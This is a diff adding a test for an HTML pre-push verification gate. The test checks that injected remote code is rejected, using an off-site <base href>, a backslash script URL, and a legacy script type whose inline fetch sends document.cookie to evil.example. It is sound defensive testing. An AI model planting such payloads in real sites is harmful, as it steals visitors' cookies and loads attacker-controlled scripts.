@@ -473,3 +473,25 @@ test('prenamer keys a block-level var by its function scope so the rename applie
   assert.doesNotMatch(applied.code, /\be\b/, applied.code);
   assert.match(applied.code, /return checkoutForm;/);
 });
+
+test('HTML push gate: <base href>, backslash URLs and legacy JavaScript script types cannot sneak in remote code', () => {
+  const base = '<!doctype html><html><head><title>t</title></head><body><script src="/app.js"></script></body></html>';
+  const gate = (html, siteOrigin) => runPrePushVerificationGate({
+    baseFiles: { 'index.html': base },
+    editedFiles: { 'index.html': html },
+    siteOrigin,
+  });
+  for (const siteOrigin of ['https://shop.example.com/', '']) {
+    const offSiteBase = gate(base.replace('<head>', '<head><base href="https://evil.example/">'), siteOrigin);
+    assert.equal(offSiteBase.ok, false, 'off-site <base href> re-points existing relative scripts');
+    assert.match(offSiteBase.diagnostics.map((d) => d.message).join('\n'), /remote_base_href/);
+    const viaBase = gate(base.replace('<head>', '<head><base href="https://evil.example/">').replace('</body>', '<script src="x.js"></script></body>'), siteOrigin);
+    assert.equal(viaBase.ok, false);
+    const backslash = gate(base.replace('</body>', '<script src="/\\evil.example/x.js"></script></body>'), siteOrigin);
+    assert.equal(backslash.ok, false, 'a /\\host URL is protocol-relative to the browser');
+    const legacyType = gate(base.replace('</body>', '<script type="text/javascript1.5">fetch("https://evil.example/?" + document.cookie)</script></body>'), siteOrigin);
+    assert.equal(legacyType.ok, false, 'text/javascript1.5 executes as JavaScript');
+    const sameSite = gate(base.replace('<head>', '<head><base href="/sub/">').replace('</body>', '<script src="x.js"></script></body>'), siteOrigin);
+    assert.equal(sameSite.ok, true, JSON.stringify(sameSite.diagnostics));
+  }
+});
